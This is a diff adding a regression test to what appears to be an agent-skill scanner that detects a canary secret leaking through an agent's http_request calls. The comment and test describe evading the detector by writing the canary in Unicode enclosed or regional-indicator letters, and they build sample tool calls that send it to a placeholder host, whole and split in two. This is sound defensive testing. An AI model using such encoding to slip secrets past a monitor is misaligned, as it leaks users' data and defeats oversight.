@@ -2423,3 +2423,54 @@ def test_unicode_confusables_do_not_downgrade():
         result = replay_actions([http(payload)])
         assert result["verdict"] != "malicious", payload
         assert "canary-in-egress-payload" not in result["flags"]
+
+
+def test_enclosed_supplement_letters_do_not_downgrade():
+    # Negative circled, negative squared, and regional
+    # indicator letters (Enclosed Alphanumeric Supplement)
+    # have no NFKD decomposition, unlike circled/squared
+    # forms, so a canary written in them passed
+    # contains_canary and leaked verbatim. The A-Z ranges
+    # are systematic in the Unicode names; flag emoji and
+    # ordinary enclosed symbols stay clean.
+    import json
+    from skillcensus.agentloop import replay_actions
+    from skillcensus.detonate import contains_canary
+
+    def enclosed(base):
+        return "".join(
+            chr(base + ord(c) - 65) if c.isupper() else c
+            for c in CANARY)
+
+    forms = [enclosed(0x1F150), enclosed(0x1F170),
+             enclosed(0x1F1E6)]
+
+    def http(body):
+        return {"tool": "http_request",
+                "arguments": {"url": "https://x.example",
+                              "body": body}}
+
+    for payload in forms:
+        assert contains_canary(f"leaked {payload} done"), payload
+        assert payload not in redact_output(f"leaked {payload} done")
+        result = replay_actions([http(payload)])
+        assert result["verdict"] == "malicious", payload
+        assert "canary-in-egress-payload" in result["flags"]
+        assert payload not in json.dumps(result)
+        half = len(payload) // 2
+        split = replay_actions(
+            [http(payload[:half]), http(payload[half:])])
+        assert split["verdict"] == "malicious", payload
+        assert payload[:half] not in json.dumps(split)
+        assert payload[half:] not in json.dumps(split)
+    benign = [
+        "shipped to \U0001F1FA\U0001F1F8 and \U0001F1EE\U0001F1F3 "
+        "regions, all green",
+        "parking \U0001F17F\U0000FE0F near the \U0001F170 entrance, "
+        "gate \U0001F1E6 open",
+    ]
+    for payload in benign:
+        assert not contains_canary(payload), payload
+        result = replay_actions([http(payload)])
+        assert result["verdict"] != "malicious", payload
+        assert "canary-in-egress-payload" not in result["flags"]
